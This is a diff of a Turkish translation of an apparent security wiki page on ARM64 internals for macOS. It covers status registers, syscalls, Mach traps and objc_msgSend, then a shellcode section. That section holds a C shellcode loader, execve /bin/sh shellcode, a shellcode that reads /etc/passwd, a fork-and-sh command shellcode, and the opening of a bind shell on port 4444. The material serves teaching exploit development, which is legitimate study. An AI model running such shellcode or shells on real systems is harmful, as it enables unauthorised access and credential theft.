+- Yürütme Durumu Kayıtçıları: Süreç davranışı (işletim sistemi tarafından yönetilir).
 
-#### Application Program Status Register (APSR)
+#### <span class="translation-source-anchor" id="application-program-status-register-apsr"></span>Uygulama Program Durum Kayıtçısı (APSR)
 
-- **`N`**, **`Z`**, **`C`**, **`V`** flag'leri (AArch64'tekiyle aynı)
-- **`Q`** flag'i: Specialized saturating arithmetic instruction'larının execution'ı sırasında **integer saturation gerçekleştiğinde** 1 olarak ayarlanır. **`1`** olarak ayarlandıktan sonra manuel olarak 0 yapılana kadar değerini korur. Ayrıca değerini implicit olarak kontrol eden herhangi bir instruction yoktur; değer manuel olarak okunmalıdır.
-- **`GE`** (Greater than or equal) flag'leri: "parallel add" ve "parallel subtract" gibi SIMD (Single Instruction, Multiple Data) işlemlerinde kullanılır. Bu işlemler, tek bir instruction içinde birden fazla data noktasının işlenmesini sağlar.
+- **`N`**, **`Z`**, **`C`**, **`V`** bayrakları (AArch64'teki gibi)
+- **`Q`** bayrağı: Özel bir doyumlu aritmetik komutunun yürütülmesi sırasında **tamsayı doyumu oluştuğunda** 1 olarak ayarlanır. **`1`** olarak ayarlandıktan sonra, elle 0 yapılana kadar bu değerini korur. Ayrıca değerini örtük olarak denetleyen herhangi bir komut yoktur; elle okunarak denetlenmelidir.
+- **`GE`** (Büyük veya eşit) bayrakları: "Paralel toplama" ve "paralel çıkarma" gibi SIMD (Tek Komut, Çoklu Veri) işlemlerinde kullanılır. Bu işlemler, tek bir komutta birden çok veri noktasının işlenmesini sağlar.
 
-Örneğin **`UADD8`** instruction'ı, iki adet 32-bit operand'dan **dört byte çiftini** paralel olarak toplar ve sonuçları bir 32-bit register'a kaydeder. Ardından bu sonuçlara göre **APSR içindeki `GE` flag'lerini** ayarlar. Her GE flag'i byte toplamalarından birine karşılık gelir ve ilgili byte çiftinin toplamasında **overflow gerçekleşip gerçekleşmediğini** belirtir.
+  Örneğin **`UADD8`** komutu, **dört bayt çiftini** (iki adet 32 bitlik işlenenden) paralel olarak toplar ve sonuçları 32 bitlik bir kayıtçıda saklar. Ardından bu sonuçlara göre **`APSR` içindeki `GE` bayraklarını ayarlar** . Her GE bayrağı, bayt eklemelerinden birine karşılık gelir ve o bayt çifti için yapılan toplamanın **taşma yapıp yapmadığını** belirtir.
 
-**`SEL`** instruction'ı, koşullu işlemler gerçekleştirmek için bu GE flag'lerini kullanır.
+  **`SEL`** yönergesi, koşullu işlemler gerçekleştirmek için bu GE bayraklarını kullanır.
 
-#### Execution State Registers
+#### <span class="translation-source-anchor" id="execution-state-registers"></span>Yürütme Durumu Kayıtları
 
-- **`J`** ve **`T`** bit'leri: **`J`** 0 olmalıdır; **`T`** 0 ise A32 instruction set'i, 1 ise T32 kullanılır.
-- **IT Block State Register** (`ITSTATE`): Bunlar 10-15 ve 25-26 bit'leridir. **`IT`** prefix'iyle başlayan bir grup içindeki instruction'ların koşullarını depolarlar.
-- **`E`** bit'i: **endianness**'i belirtir.
-- **Mode and Exception Mask Bits** (0-4): Mevcut execution state'i belirler. 5. bit, programın 32-bit (1) veya 64-bit (0) olarak çalışıp çalışmadığını belirtir. Diğer 4 bit ise **mevcut kullanılan exception mode**'unu gösterir (bir exception meydana geldiğinde ve işlenirken). Ayarlanan sayı, bu exception işlenirken başka bir exception tetiklenmesi durumundaki **mevcut priority**'yi belirtir.
+- **`J`** ve **`T`** bitleri: **`J`** 0 olmalıdır ve **`T`** 0 ise A32 komut kümesi kullanılır; 1 ise T32 kullanılır.
+- **IT Blok Durumu Kaydı** (`ITSTATE`): Bunlar 10–15 ve 25–26. bitlerdir. **`IT`** önekiyle başlayan bir gruptaki yönergelerin koşullarını saklarlar.
+- **`E`** biti: **bayt sırasını** belirtir.
+- **Mod ve İstisna Maskesi Bitleri** (0–4): Geçerli yürütme durumunu belirlerler. **5.** bit, programın 32 bit (1) mi yoksa 64 bit (0) mi çalıştığını belirtir. Diğer 4 bit, **şu anda kullanılan istisna modunu** belirtir (bir istisna oluştuğunda ve işlenirken). Ayarlanan değer, bu istisna işlenirken başka bir istisna tetiklenmesi durumunda **geçerli önceliği belirtir** .
 
 <figure><img src="../../../images/image (1200).png" alt=""><figcaption></figcaption></figure>
 
-- **`AIF`**: Bazı exception'lar **`A`**, `I`, `F` bit'leri kullanılarak devre dışı bırakılabilir. **`A`** 1 ise **asynchronous abort'lar** tetiklenir. **`I`**, harici donanım **Interrupt Requests**'lerine (IRQ'lar) yanıt verilmesini yapılandırır. `F` ise **Fast Interrupt Requests** (FIR'lar) ile ilgilidir.
+- **`AIF`**: **`A`**, `I` ve `F` bitleri kullanılarak belirli istisnalar devre dışı bırakılabilir. **`A`** 1 ise **eşzamansız kesmeler** tetiklenir. **`I`** , harici donanımdan gelen **kesme isteklerine** (IRQ) yanıt verilmesini yapılandırır. F ise **hızlı kesme istekleriyle** (FIR) ilgilidir.
 
 ## macOS
 
-### BSD syscalls
+### <span class="translation-source-anchor" id="bsd-syscalls"></span>BSD sistem çağrıları
 
-[**syscalls.master**](https://opensource.apple.com/source/xnu/xnu-1504.3.12/bsd/kern/syscalls.master) dosyasına bakın veya `cat /Library/Developer/CommandLineTools/SDKs/MacOSX.sdk/usr/include/sys/syscall.h` komutunu çalıştırın. BSD syscall'larında **x16 > 0** olacaktır.
+[**syscalls.master**](https://opensource.apple.com/source/xnu/xnu-1504.3.12/bsd/kern/syscalls.master) dosyasına göz atın veya `cat /Library/Developer/CommandLineTools/SDKs/MacOSX.sdk/usr/include/sys/syscall.h` komutunu çalıştırın. BSD sistem çağrılarında **x16 > 0** olur.
 
-### Mach Traps
+### <span class="translation-source-anchor" id="mach-traps"></span>Mach Tuzakları
 
-[**syscall_sw.c**](https://opensource.apple.com/source/xnu/xnu-3789.1.32/osfmk/kern/syscall_sw.c.auto.html) içinde `mach_trap_table`'a ve [**mach_traps.h**](https://opensource.apple.com/source/xnu/xnu-3789.1.32/osfmk/mach/mach_traps.h) içinde prototype'lara bakın. Mach trap'lerinin maksimum sayısı `MACH_TRAP_TABLE_COUNT` = 128'dir. Mach trap'lerinde **x16 < 0** olur; bu nedenle önceki listedeki numaraları **eksi** işaretiyle çağırmanız gerekir: **`_kernelrpc_mach_vm_allocate_trap`**, **`-10`**'dur.
+[**syscall_sw.c**](https://opensource.apple.com/source/xnu/xnu-3789.1.32/osfmk/kern/syscall_sw.c.auto.html) dosyasındaki `mach_trap_table` tablosuna ve [**mach_traps.h**](https://opensource.apple.com/source/xnu/xnu-3789.1.32/osfmk/mach/mach_traps.h) dosyasındaki prototiplere göz atın. Mach tuzaklarının en büyük sayısı `MACH_TRAP_TABLE_COUNT` = 128'dir. Mach tuzaklarında **x16 < 0** olur; bu nedenle önceki listedeki numaraları **eksi işaretiyle** çağırmanız gerekir: **`_kernelrpc_mach_vm_allocate_trap`** için değer **`-10`**'dur.
 
-Bu (ve BSD) syscall'larının nasıl çağrıldığını görmek için bir disassembler'da **`libsystem_kernel.dylib`** dosyasını da inceleyebilirsiniz:
+Bu (ve BSD) sistem çağrılarının nasıl çağrıldığını bulmak için bir sökümleyicide **`libsystem_kernel.dylib`** dosyasını da inceleyebilirsiniz:
+
 ```bash
 # macOS
 dyldex -e libsystem_kernel.dylib /System/Volumes/Preboot/Cryptexes/OS/System/Library/dyld/dyld_shared_cache_arm64e
@@ -340,32 +346,34 @@ dyldex -e libsystem_kernel.dylib /System/Volumes/Preboot/Cryptexes/OS/System/Lib
 # iOS
 dyldex -e libsystem_kernel.dylib /System/Library/Caches/com.apple.dyld/dyld_shared_cache_arm64
 ```
-Ida ve **Ghidra**'nın cache'i yalnızca cache'i vererek **specific dylibs**'leri decompile edebildiğini unutmayın.
+
+**Ida** ve **Ghidra** da yalnızca önbelleği sağlayarak önbellekteki **belirli dylib dosyalarını** kaynak koda dönüştürebilir.
 
 > [!TIP]
-> Bazen **`libsystem_kernel.dylib`** dosyasındaki **decompiled** kodu kontrol etmek, **source code**'u kontrol etmekten **daha** kolaydır; çünkü bazı syscall'ların (BSD ve Mach) kodu script'ler aracılığıyla oluşturulur (source code içindeki yorumları kontrol edin), dylib içinde ise neyin çağrıldığını görebilirsiniz.
+> Bazen **`libsystem_kernel.dylib`** dosyasındaki **tersine derlenmiş** kodu incelemek, **kaynak kodu** incelemekten **daha** kolaydır; çünkü bazı sistem çağrılarının (BSD ve Mach) kodu betiklerle oluşturulur (kaynak koddaki yorumlara bakın), oysa dylib dosyasında gerçekte neyin çağrıldığını görebilirsiniz.
 
-### machdep calls
+### <span class="translation-source-anchor" id="machdep-calls"></span>machdep çağrıları
 
-XNU, machine dependent olarak adlandırılan başka bir çağrı türünü de destekler. Bu çağrıların numaraları mimariye bağlıdır ve ne çağrıların ne de numaraların sabit kalacağı garanti edilir.
+XNU, makineye bağımlı adı verilen başka bir çağrı türünü destekler. Bu çağrıların numaraları mimariye bağlıdır; ne çağrıların ne de numaralarının sabit kalacağı garanti edilir.
 
-### comm page
+### <span class="translation-source-anchor" id="comm-page"></span>comm sayfası
 
-Bu, kernel tarafından sahip olunan ve her users process'in address space'ine map edilen bir memory page'dir. Kernel servisleri için user mode'dan kernel space'e geçişi, syscall kullanmaktan daha hızlı hâle getirmek amacıyla tasarlanmıştır; çünkü bu servisler o kadar sık kullanılır ki bu geçişi gerçekleştirmek çok verimsiz olurdu.
+Bu, her kullanıcının işlem adres alanına eşlenen, çekirdeğin sahibi olduğu bir bellek sayfasıdır. Bu geçiş çok verimsiz olacağından, sık kullanılan çekirdek hizmetlerinde kullanıcı kipinden çekirdek alanına geçişi sistem çağrıları kullanmaktan daha hızlı hâle getirmeyi amaçlar.
 
-Örneğin `gettimeofdate` çağrısı, `timeval` değerini doğrudan comm page'den okur.
+Örneğin `gettimeofdate` çağrısı, `timeval` değerini doğrudan comm sayfasından okur.
 
 ### objc_msgSend
 
-Bu function'ı Objective-C veya Swift programlarında kullanılırken görmek son derece yaygındır. Bu function, bir Objective-C object'in method'unu çağırmayı sağlar.
+Bu işlev, bir mesajı Objective-C nesnesine gönderdiği için Objective-C ve Swift ikili dosyalarında yaygın olarak kullanılır.
 
-Parameters ([daha fazla bilgi için docs](https://developer.apple.com/documentation/objectivec/1456712-objc_msgsend)):<sup>[[4]](#references)</sup>
+Parametreler ([belgelerde daha fazla bilgi](https://developer.apple.com/documentation/objectivec/1456712-objc_msgsend)):<sup>[[4]](#references)</sup>
 
-- x0: self -> Instance'a pointer
-- x1: op -> Method'un selector'ı
-- x2... -> Invoked method'un geri kalan arguments'ları
+- x0: self -> Örneğe işaretçi
+- x1: op -> Yöntemin seçicisi
+- x2... -> Çağrılan yöntemin diğer bağımsız değişkenleri
 
-Dolayısıyla, bu function'a branch etmeden önce breakpoint koyarsanız, aşağıdaki komutla lldb içinde neyin invoked edildiğini kolayca bulabilirsiniz (bu örnekte object, bir command çalıştıracak olan `NSConcreteTask` içindeki bir object'i çağırır):
+Bu nedenle, bu işleve dallanmadan önce bir kesme noktası koyarsanız, lldb'de neyin çağrıldığını kolayca bulabilirsiniz (bu örnekte nesne, bir komutu çalıştıracak `NSConcreteTask` nesnesini çağırıyor):
+
 ```bash
 # Right in the line were objc_msgSend will be called
 (lldb) po $x0
@@ -383,32 +391,34 @@ Dolayısıyla, bu function'a branch etmeden önce breakpoint koyarsanız, aşağ
 whoami
 )
 ```
+
 > [!TIP]
-> **`NSObjCMessageLoggingEnabled=1`** env variable'ı ayarlanarak, bu function'ın çağrıldığı zamanı `/tmp/msgSends-pid` gibi bir file'a loglamak mümkündür.
+> Ortam değişkeni **`NSObjCMessageLoggingEnabled=1`** ayarlanarak, bu işlevin ne zaman çağrıldığını `/tmp/msgSends-pid` gibi bir dosyaya kaydetmek mümkündür.
 >
-> Ayrıca, **`OBJC_HELP=1`** ayarlanıp herhangi bir binary çağrıldığında, belirli Objc-C action'ları gerçekleştiğinde **log** almak için kullanabileceğiniz diğer environment variable'ları görebilirsiniz.
+> Ayrıca, **`OBJC_HELP=1`** ayarlayıp herhangi bir ikili dosyayı çağırarak, belirli Objc-C eylemleri gerçekleştiğinde bunları **kaydetmek** için kullanabileceğiniz başka ortam değişkenlerini görebilirsiniz.
 
-Bu function çağrıldığında, belirtilen instance'ın çağrılan method'unu bulmak gerekir; bunun için farklı aramalar yapılır:
+Bu işlev çağrıldığında, belirtilen örneğin çağrılan yöntemini bulmak gerekir; bunun için farklı aramalar yapılır:
 
-- Optimistic cache lookup gerçekleştir:
-- Başarılıysa tamamlandı
-- runtimeLock'u (read) edin
-- Eğer (realize && !cls->realized) class'ı realize et
-- Eğer (initialize && !cls->initialized) class'ı initialize et
-- Class'ın kendi cache'ini dene:
-- Başarılıysa tamamlandı
-- Class method list'ini dene:
-- Bulunursa cache'i doldur ve tamamlandı
-- Superclass cache'ini dene:
-- Başarılıysa tamamlandı
-- Superclass method list'ini dene:
-- Bulunursa cache'i doldur ve tamamlandı
-- Eğer (resolver) method resolver'ı dene ve class lookup'tan itibaren tekrarla
-- Hâlâ buradaysa (= diğer her şey başarısız oldu) forwarder'ı dene
+- İyimser önbellek araması yap:
+  - Başarılıysa tamamla
+- runtimeLock kilidini edin (okuma)
+  - Eğer (realize && !cls->realized) sınıfı gerçekleştir
+  - Eğer (initialize && !cls->initialized) sınıfı başlat
+- Sınıfın kendi önbelleğinde ara:
+  - Başarılıysa tamamla
+- Sınıf yöntemleri listesinde ara:
+  - Bulunursa önbelleği doldur ve tamamla
+- Üst sınıfın önbelleğinde ara:
+  - Başarılıysa tamamla
+- Üst sınıfın yöntem listesini dene:
+  - Bulunursa önbelleği doldur ve tamamla
+- (Çözücü varsa) yöntem çözücüyü dene ve sınıf aramasından itibaren tekrarla
+- Hâlâ buradaysa (= diğer tüm yöntemler başarısız olduysa) yönlendiriciyi dene
 
-### Shellcodes
+### <span class="translation-source-anchor" id="shellcodes"></span>Shellcode’lar
 
 Derlemek için:
+
 ```bash
 as -o shell.o shell.s
 ld -o shell shell.o -macosx_version_min 13.0 -lSystem -L /Library/Developer/CommandLineTools/SDKs/MacOSX.sdk/usr/lib
@@ -416,23 +426,29 @@ ld -o shell shell.o -macosx_version_min 13.0 -lSystem -L /Library/Developer/Comm
 # You could also use this
 ld -o shell shell.o -syslibroot $(xcrun -sdk macosx --show-sdk-path) -lSystem
 ```
-Byte'ları çıkarmak için:
+
+Baytları çıkarmak için:
+
 ```bash
 # Code from https://github.com/daem0nc0re/macOS_ARM64_Shellcode/blob/b729f716aaf24cbc8109e0d94681ccb84c0b0c9e/helper/extract.sh
 for c in $(objdump -d "s.o" | grep -E '[0-9a-f]+:' | cut -f 1 | cut -d : -f 2) ; do
-echo -n '\\x'$c
+    echo -n '\\x'$c
 done
 ```
+
 Daha yeni macOS sürümleri için:
+
 ```bash
 # Code from https://github.com/daem0nc0re/macOS_ARM64_Shellcode/blob/fc0742e9ebaf67c6a50f4c38d59459596e0a6c5d/helper/extract.sh
 for s in $(objdump -d "s.o" | grep -E '[0-9a-f]+:' | cut -f 1 | cut -d : -f 2) ; do
-echo -n $s | awk '{for (i = 7; i > 0; i -= 2) {printf "\\x" substr($0, i, 2)}}'
+    echo -n $s | awk '{for (i = 7; i > 0; i -= 2) {printf "\\x" substr($0, i, 2)}}'
 done
 ```
+
 <details>
 
-<summary>Shellcode'u test etmek için C kodu</summary>
+<summary>Shellcode’u test etmek için C kodu</summary>
+
 ```c
 // code from https://github.com/daem0nc0re/macOS_ARM64_Shellcode/blob/master/helper/loader.c
 // gcc loader.c -o loader
@@ -446,94 +462,100 @@ int (*sc)();
 char shellcode[] = "<INSERT SHELLCODE HERE>";
 
 int main(int argc, char **argv) {
-printf("[>] Shellcode Length: %zd Bytes\n", strlen(shellcode));
+    printf("[>] Shellcode Length: %zd Bytes\n", strlen(shellcode));
 
-void *ptr = mmap(0, 0x1000, PROT_WRITE | PROT_READ, MAP_ANON | MAP_PRIVATE | MAP_JIT, -1, 0);
+    void *ptr = mmap(0, 0x1000, PROT_WRITE | PROT_READ, MAP_ANON | MAP_PRIVATE | MAP_JIT, -1, 0);
 
-if (ptr == MAP_FAILED) {
-perror("mmap");
-exit(-1);
-}
-printf("[+] SUCCESS: mmap\n");
-printf("    |-> Return = %p\n", ptr);
+    if (ptr == MAP_FAILED) {
+        perror("mmap");
+        exit(-1);
+    }
+    printf("[+] SUCCESS: mmap\n");
+    printf("    |-> Return = %p\n", ptr);
 
-void *dst = memcpy(ptr, shellcode, sizeof(shellcode));
-printf("[+] SUCCESS: memcpy\n");
-printf("    |-> Return = %p\n", dst);
+    void *dst = memcpy(ptr, shellcode, sizeof(shellcode));
+    printf("[+] SUCCESS: memcpy\n");
+    printf("    |-> Return = %p\n", dst);
 
-int status = mprotect(ptr, 0x1000, PROT_EXEC | PROT_READ);
+    int status = mprotect(ptr, 0x1000, PROT_EXEC | PROT_READ);
 
-if (status == -1) {
-perror("mprotect");
-exit(-1);
-}
-printf("[+] SUCCESS: mprotect\n");
-printf("    |-> Return = %d\n", status);
+    if (status == -1) {
+        perror("mprotect");
+        exit(-1);
+    }
+    printf("[+] SUCCESS: mprotect\n");
+    printf("    |-> Return = %d\n", status);
 
-printf("[>] Trying to execute shellcode...\n");
+    printf("[>] Trying to execute shellcode...\n");
 
-sc = ptr;
-sc();
+    sc = ptr;
+    sc();
 
-return 0;
+    return 0;
 }
 ```
+
 </details>
 
-#### Shell
+#### <span class="translation-source-anchor" id="shell"></span>Kabuk
 
 [**Buradan**](https://github.com/daem0nc0re/macOS_ARM64_Shellcode/blob/master/shell.s) alınmış ve açıklanmıştır.<sup>[[1]](#references)</sup>
 
 {{#tabs}}
 {{#tab name="with adr"}}
+
 ```armasm
 .section __TEXT,__text ; This directive tells the assembler to place the following code in the __text section of the __TEXT segment.
 .global _main         ; This makes the _main label globally visible, so that the linker can find it as the entry point of the program.
 .align 2              ; This directive tells the assembler to align the start of the _main function to the next 4-byte boundary (2^2 = 4).
 
 _main:
-adr  x0, sh_path  ; This is the address of "/bin/sh".
-mov  x1, xzr      ; Clear x1, because we need to pass NULL as the second argument to execve.
-mov  x2, xzr      ; Clear x2, because we need to pass NULL as the third argument to execve.
-mov  x16, #59     ; Move the execve syscall number (59) into x16.
-svc  #0x1337      ; Make the syscall. The number 0x1337 doesn't actually matter, because the svc instruction always triggers a supervisor call, and the exact action is determined by the value in x16.
+    adr  x0, sh_path  ; This is the address of "/bin/sh".
+    mov  x1, xzr      ; Clear x1, because we need to pass NULL as the second argument to execve.
+    mov  x2, xzr      ; Clear x2, because we need to pass NULL as the third argument to execve.
+    mov  x16, #59     ; Move the execve syscall number (59) into x16.
+    svc  #0x1337      ; Make the syscall. The number 0x1337 doesn't actually matter, because the svc instruction always triggers a supervisor call, and the exact action is determined by the value in x16.
 
 sh_path: .asciz "/bin/sh"
 ```
+
 {{#endtab}}
 
 {{#tab name="with stack"}}
+
 ```armasm
 .section __TEXT,__text ; This directive tells the assembler to place the following code in the __text section of the __TEXT segment.
 .global _main         ; This makes the _main label globally visible, so that the linker can find it as the entry point of the program.
 .align 2              ; This directive tells the assembler to align the start of the _main function to the next 4-byte boundary (2^2 = 4).
 
 _main:
-; We are going to build the string "/bin/sh" and place it on the stack.
+    ; We are going to build the string "/bin/sh" and place it on the stack.
 
-mov  x1, #0x622F  ; Move the lower half of "/bi" into x1. 0x62 = 'b', 0x2F = '/'.
-movk x1, #0x6E69, lsl #16 ; Move the next half of "/bin" into x1, shifted left by 16. 0x6E = 'n', 0x69 = 'i'.
-movk x1, #0x732F, lsl #32 ; Move the first half of "/sh" into x1, shifted left by 32. 0x73 = 's', 0x2F = '/'.
-movk x1, #0x68, lsl #48   ; Move the last part of "/sh" into x1, shifted left by 48. 0x68 = 'h'.
+    mov  x1, #0x622F  ; Move the lower half of "/bi" into x1. 0x62 = 'b', 0x2F = '/'.
+    movk x1, #0x6E69, lsl #16 ; Move the next half of "/bin" into x1, shifted left by 16. 0x6E = 'n', 0x69 = 'i'.
+    movk x1, #0x732F, lsl #32 ; Move the first half of "/sh" into x1, shifted left by 32. 0x73 = 's', 0x2F = '/'.
+    movk x1, #0x68, lsl #48   ; Move the last part of "/sh" into x1, shifted left by 48. 0x68 = 'h'.
 
-str  x1, [sp, #-8] ; Store the value of x1 (the "/bin/sh" string) at the location `sp - 8`.
+    str  x1, [sp, #-8] ; Store the value of x1 (the "/bin/sh" string) at the location `sp - 8`.
 
-; Prepare arguments for the execve syscall.
+    ; Prepare arguments for the execve syscall.
 
-mov  x1, #8       ; Set x1 to 8.
-sub  x0, sp, x1   ; Subtract x1 (8) from the stack pointer (sp) and store the result in x0. This is the address of "/bin/sh" string on the stack.
-mov  x1, xzr      ; Clear x1, because we need to pass NULL as the second argument to execve.
-mov  x2, xzr      ; Clear x2, because we need to pass NULL as the third argument to execve.
+    mov  x1, #8       ; Set x1 to 8.
+    sub  x0, sp, x1   ; Subtract x1 (8) from the stack pointer (sp) and store the result in x0. This is the address of "/bin/sh" string on the stack.
+    mov  x1, xzr      ; Clear x1, because we need to pass NULL as the second argument to execve.
+    mov  x2, xzr      ; Clear x2, because we need to pass NULL as the third argument to execve.
 
-; Make the syscall.
+    ; Make the syscall.
 
-mov  x16, #59     ; Move the execve syscall number (59) into x16.
-svc  #0x1337      ; Make the syscall. The number 0x1337 doesn't actually matter, because the svc instruction always triggers a supervisor call, and the exact action is determined by the value in x16.
+    mov  x16, #59     ; Move the execve syscall number (59) into x16.
+    svc  #0x1337      ; Make the syscall. The number 0x1337 doesn't actually matter, because the svc instruction always triggers a supervisor call, and the exact action is determined by the value in x16.
 
 ```
+
 {{#endtab}}
 
 {{#tab name="with adr for linux"}}
+
 ```armasm
 ; From https://8ksec.io/arm64-reversing-and-exploitation-part-5-writing-shellcode-8ksec-blogs/
 .section __TEXT,__text ; This directive tells the assembler to place the following code in the __text section of the __TEXT segment.
@@ -541,80 +563,84 @@ svc  #0x1337      ; Make the syscall. The number 0x1337 doesn't actually matter,
 .align 2              ; This directive tells the assembler to align the start of the _main function to the next 4-byte boundary (2^2 = 4).
 
 _main:
-adr  x0, sh_path  ; This is the address of "/bin/sh".
-mov  x1, xzr      ; Clear x1, because we need to pass NULL as the second argument to execve.
-mov  x2, xzr      ; Clear x2, because we need to pass NULL as the third argument to execve.
-mov  x16, #59     ; Move the execve syscall number (59) into x16.
-svc  #0x1337      ; Make the syscall. The number 0x1337 doesn't actually matter, because the svc instruction always triggers a supervisor call, and the exact action is determined by the value in x16.
+    adr  x0, sh_path  ; This is the address of "/bin/sh".
+    mov  x1, xzr      ; Clear x1, because we need to pass NULL as the second argument to execve.
+    mov  x2, xzr      ; Clear x2, because we need to pass NULL as the third argument to execve.
+    mov  x16, #59     ; Move the execve syscall number (59) into x16.
+    svc  #0x1337      ; Make the syscall. The number 0x1337 doesn't actually matter, because the svc instruction always triggers a supervisor call, and the exact action is determined by the value in x16.
 
 sh_path: .asciz "/bin/sh"
 ```
+
 {{#endtab}}
 {{#endtabs}}
 
-#### cat ile oku
+#### <span class="translation-source-anchor" id="read-with-cat"></span>cat ile oku
 
-Amaç `execve("/bin/cat", ["/bin/cat", "/etc/passwd"], NULL)` çalıştırmaktır; bu nedenle ikinci argüman (x1), parametrelerden oluşan bir dizidir (bellekte bu, adreslerin yığını anlamına gelir).
+Bu örnek `execve("/bin/cat", ["/bin/cat", "/etc/passwd"], NULL)` çağrısını yapar. `x1` yazmacı, iki dizgeye işaret eden göstergeleri içeren, null ile sonlandırılmış bağımsız değişken vektörünü gösterir.
+
 ```armasm
 .section __TEXT,__text     ; Begin a new section of type __TEXT and name __text
 .global _main              ; Declare a global symbol _main
 .align 2                   ; Align the beginning of the following code to a 4-byte boundary
 
 _main:
-; Prepare the arguments for the execve syscall
-sub sp, sp, #48        ; Allocate space on the stack
-mov x1, sp             ; x1 will hold the address of the argument array
-adr x0, cat_path
-str x0, [x1]           ; Store the address of "/bin/cat" as the first argument
-adr x0, passwd_path    ; Get the address of "/etc/passwd"
-str x0, [x1, #8]       ; Store the address of "/etc/passwd" as the second argument
-str xzr, [x1, #16]     ; Store NULL as the third argument (end of arguments)
+    ; Prepare the arguments for the execve syscall
+    sub sp, sp, #48        ; Allocate space on the stack
+    mov x1, sp             ; x1 will hold the address of the argument array
+    adr x0, cat_path
+    str x0, [x1]           ; Store the address of "/bin/cat" as the first argument
+    adr x0, passwd_path    ; Get the address of "/etc/passwd"
+    str x0, [x1, #8]       ; Store the address of "/etc/passwd" as the second argument
+    str xzr, [x1, #16]     ; Store NULL as the third argument (end of arguments)
 
-adr x0, cat_path
-mov x2, xzr            ; Clear x2 to hold NULL (no environment variables)
-mov x16, #59           ; Load the syscall number for execve (59) into x8
-svc 0                  ; Make the syscall
+    adr x0, cat_path
+    mov x2, xzr            ; Clear x2 to hold NULL (no environment variables)
+    mov x16, #59           ; Load the syscall number for execve (59) into x8
+    svc 0                  ; Make the syscall
 
 
 cat_path: .asciz "/bin/cat"
 .align 2
 passwd_path: .asciz "/etc/passwd"
 ```
-#### Ana işlem öldürülmesin diye fork üzerinden sh ile komut çağırma
+
+#### <span class="translation-source-anchor" id="invoke-command-with-sh-from-a-fork-so-the-main-process-is-not-killed"></span>Ana sürecin sonlandırılmaması için komutu fork ile oluşturulan bir alt süreçte sh kullanarak çağır
+
 ```armasm
 .section __TEXT,__text     ; Begin a new section of type __TEXT and name __text
 .global _main              ; Declare a global symbol _main
 .align 2                   ; Align the beginning of the following code to a 4-byte boundary
 
 _main:
-; Prepare the arguments for the fork syscall
-mov x16, #2            ; Load the syscall number for fork (2) into x8
-svc 0                  ; Make the syscall
-cmp x1, #0             ; In macOS, if x1 == 0, it's parent process, https://opensource.apple.com/source/xnu/xnu-7195.81.3/libsyscall/custom/__fork.s.auto.html
-beq _loop              ; If not child process, loop
+    ; Prepare the arguments for the fork syscall
+    mov x16, #2            ; Load the syscall number for fork (2) into x8
+    svc 0                  ; Make the syscall
+    cmp x1, #0             ; In macOS, if x1 == 0, it's parent process, https://opensource.apple.com/source/xnu/xnu-7195.81.3/libsyscall/custom/__fork.s.auto.html
+    beq _loop              ; If not child process, loop
 
-; Prepare the arguments for the execve syscall
+    ; Prepare the arguments for the execve syscall
 
-sub sp, sp, #64        ; Allocate space on the stack
-mov x1, sp             ; x1 will hold the address of the argument array
-adr x0, sh_path
-str x0, [x1]           ; Store the address of "/bin/sh" as the first argument
-adr x0, sh_c_option    ; Get the address of "-c"
-str x0, [x1, #8]       ; Store the address of "-c" as the second argument
-adr x0, touch_command  ; Get the address of "touch /tmp/lalala"
-str x0, [x1, #16]      ; Store the address of "touch /tmp/lalala" as the third argument
-str xzr, [x1, #24]     ; Store NULL as the fourth argument (end of arguments)
+    sub sp, sp, #64        ; Allocate space on the stack
+    mov x1, sp             ; x1 will hold the address of the argument array
+    adr x0, sh_path
+    str x0, [x1]           ; Store the address of "/bin/sh" as the first argument
+    adr x0, sh_c_option    ; Get the address of "-c"
+    str x0, [x1, #8]       ; Store the address of "-c" as the second argument
+    adr x0, touch_command  ; Get the address of "touch /tmp/lalala"
+    str x0, [x1, #16]      ; Store the address of "touch /tmp/lalala" as the third argument
+    str xzr, [x1, #24]     ; Store NULL as the fourth argument (end of arguments)
 
-adr x0, sh_path
-mov x2, xzr            ; Clear x2 to hold NULL (no environment variables)
-mov x16, #59           ; Load the syscall number for execve (59) into x8
-svc 0                  ; Make the syscall
+    adr x0, sh_path
+    mov x2, xzr            ; Clear x2 to hold NULL (no environment variables)
+    mov x16, #59           ; Load the syscall number for execve (59) into x8
+    svc 0                  ; Make the syscall
 
 
 _exit:
-mov x16, #1            ; Load the syscall number for exit (1) into x8
-mov x0, #0             ; Set exit status code to 0
-svc 0                  ; Make the syscall
+    mov x16, #1            ; Load the syscall number for exit (1) into x8
+    mov x0, #0             ; Set exit status code to 0
+    svc 0                  ; Make the syscall
 
 _loop: b _loop
 
@@ -624,164 +650,171 @@ sh_c_option: .asciz "-c"
 .align 2
 touch_command: .asciz "touch /tmp/lalala"
 ```
-#### Bind shell
 
-[https://raw.githubusercontent.com/daem0nc0re/macOS_ARM64_Shellcode/master/bindshell.s](https://raw.githubusercontent.com/daem0nc0re/macOS_ARM64_Shellcode/master/bindshell.s) adresindeki **4444 portundaki** Bind shell<sup>[[2]](#references)</sup>.
+#### <span class="translation-source-anchor" id="bind-shell"></span>Bağlanan kabuk
+
+[https://raw.githubusercontent.com/daem0nc0re/macOS_ARM64_Shellcode/master/bindshell.s](https://raw.githubusercontent.com/daem0nc0re/macOS_ARM64_Shellcode/master/bindshell.s) kaynağından, **4444 numaralı bağlantı noktasında**<sup>[[2]](#references)</sup> bağlanan kabuk
+
 ```armasm
 .section __TEXT,__text
 .global _main
 .align 2
 _main:
 call_socket:
-// s = socket(AF_INET = 2, SOCK_STREAM = 1, 0)
-mov  x16, #97
-lsr  x1, x16, #6
-lsl  x0, x1, #1
-mov  x2, xzr
-svc  #0x1337
+    // s = socket(AF_INET = 2, SOCK_STREAM = 1, 0)
+    mov  x16, #97
+    lsr  x1, x16, #6
+    lsl  x0, x1, #1
+    mov  x2, xzr
+    svc  #0x1337
 
-// save s
-mvn  x3, x0
+    // save s
+    mvn  x3, x0
 
 call_bind:
-/*
-* bind(s, &sockaddr, 0x10)
-*
-* struct sockaddr_in {
-*     __uint8_t       sin_len;     // sizeof(struct sockaddr_in) = 0x10
-*     sa_family_t     sin_family;  // AF_INET = 2
-*     in_port_t       sin_port;    // 4444 = 0x115C
-*     struct  in_addr sin_addr;    // 0.0.0.0 (4 bytes)
-*     char            sin_zero[8]; // Don't care
-* };
-*/
-mov  x1, #0x0210
-movk x1, #0x5C11, lsl #16
-str  x1, [sp, #-8]
-mov  x2, #8
-sub  x1, sp, x2
